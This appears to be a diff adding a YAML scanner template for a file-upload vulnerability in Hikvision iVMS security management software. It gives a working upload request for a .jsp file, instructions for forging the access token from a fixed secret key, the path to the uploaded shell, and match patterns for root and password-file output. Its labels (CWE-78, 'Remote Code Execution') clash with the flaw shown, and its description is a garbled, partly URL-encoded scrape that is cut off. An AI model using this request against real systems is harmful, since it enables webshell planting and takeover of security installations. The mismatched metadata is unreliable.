@@ -1,0 +1,103 @@
+Id:
+VulnIde: 'vuln-Tss-4436'
+Name: '海康iVMS综合安防存在文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/eps/api/resourceOperations/upload?token='
+    Headers: |-
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Cookie: ISMS_8700_Sessionname=A29E70BEA1FDA82E2CF0805C3A389988
+      Content-Type: multipart/form-data;boundary=----WebKitFormBoundaryGEJwiloiPo
+    PostData: |-
+      ------WebKitFormBoundaryGEJwiloiPo
+      Content-Disposition: form-data; name="fileUploader";filename="dudesite.jsp"
+      Content-Type: image/jpeg
+      dudesite
+      ------WebKitFormBoundaryGEJwiloiPo
+      token值需要进行MD5(http://ip:port/eps/api/resourceOperations/uploadsecretKeyIbuilding)的值（32位大写）
+      显示上传成功且返回了resourceUuid值
+      验证路径：http://ip:port/eps/upload/resourceUuid的值.jsp%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】海康iVMS综合安防存在文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cp%3E# 海康iVMS综合安防存在文件上传漏洞%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-03-15%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：海康威视iVMS系统存在在野 0day 漏洞，攻击者通过获取密钥任意构造token，请求/resourceOperations/upload接口任意上传文件，导致获取服务器webshell权限，同时可远程进行恶意代码执行。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：web.body="/views/home/file/installPackage.rar"%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /eps/api/resourceOperations/upload HTTP/1.1
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Cookie: ISMS_8700_Sessionname=7634604FBE659A8532E666FE4AA41BE9
+  Upgrade-Insecure-Requests: 1
+  service=http%3A%2F%2Fip:port%3Ax%2Fhome%2Findex.action%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E响应代码特征：200%3C/p%3E%3C/blockquote%3E%3Cp%3E%3
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-3486）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=103486
+  http://ip:port/eps/api/resourceOperations/uploadsecretKeyIbuilding
+  http://ip:port/eps/upload/resourceUuid的值.jsp%3C/pre%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康iVMS综合安防存在文件上传漏洞
+    Description: |
+      【语料描述】海康iVMS综合安防存在文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cp%3E# 海康iVMS综合安防存在文件上传漏洞%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-03-15%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：海康威视iVMS系统存在在野 0day 漏洞，攻击者通过获取密钥任意构造token，请求/resourceOperations/upload接口任意上传文件，导致获取服务器webshell权限，同时可远程进行恶意代码执行。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：web.body="/views/home/file/installPackage.rar"%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /eps/api/resourceOperations/upload HTTP/1.1
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Cookie: ISMS_8700_Sessionname=7634604FBE659A8532E666FE4AA41BE9
+      Upgrade-Insecure-Requests: 1
+      service=http%3A%2F%2Fip:port%3Ax%2Fhome%2Findex.action%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E响应代码特征：200%3C/p%3E%3C/blockquote%3E%3Cp%3E%3
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-3486）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-3486)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-3486). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
